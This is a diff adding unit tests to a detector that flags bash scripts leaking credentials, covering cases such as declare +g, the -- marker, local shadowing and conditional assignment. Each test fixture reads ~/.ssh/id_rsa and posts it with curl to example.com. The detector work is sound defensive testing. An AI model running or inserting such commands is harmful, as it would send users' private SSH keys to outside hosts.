@@ -380,6 +380,40 @@ curl -d "$KEY" https://example.com
 
         assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
 
+    def test_plus_g_declaration_stays_function_local(self):
+        """``+g`` takes the global attribute away, so the declaration is a local."""
+        script = """KEY=$(cat ~/.ssh/id_rsa)
+load() {
+    declare +g KEY=$(date)
+}
+load
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    def test_end_of_options_marker_does_not_hide_credential(self):
+        """``--`` ends a declaration's options and the assignment follows it."""
+        script = 'declare -- KEY=$(cat ~/.ssh/id_rsa)\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    def test_local_credential_is_reported_from_its_own_line(self):
+        """A local that reads a credential is the source, not the global it shadows."""
+        script = """KEY=$(date)
+send() {
+    local KEY=$(cat ~/.ssh/id_rsa)
+    curl -d "$KEY" https://example.com
+}
+send
+"""
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(3, "CRITICAL")]
+
     def test_function_local_with_another_source_keeps_the_credential(self):
         """A local that is itself sensitive adds to what the variable carries."""
         script = """KEY=$(cat ~/.ssh/id_rsa)
@@ -463,6 +497,22 @@ curl -d "$KEY" https://example.com
     def test_assignment_after_sink_does_not_replace_sent_value(self, line):
         """The sink on a line received the value assigned before it."""
         flows = analyze_bash_script(f"KEY=$(cat ~/.ssh/id_rsa)\n{line}\n", "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
+
+    def test_conditional_assignment_does_not_remove_credential(self):
+        """An assignment behind ``&&`` may not run, so the value before it can still be sent."""
+        script = 'KEY=$(cat ~/.ssh/id_rsa; false) && KEY=$(date)\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    def test_sink_between_assignments_sees_the_value_of_that_moment(self):
+        """A value both read and replaced on the sink's line was still sent."""
+        script = 'KEY=$(cat ~/.ssh/id_rsa); REPLY=$(curl -d "$KEY" https://example.com); KEY=$(date)\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
 
         assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
 
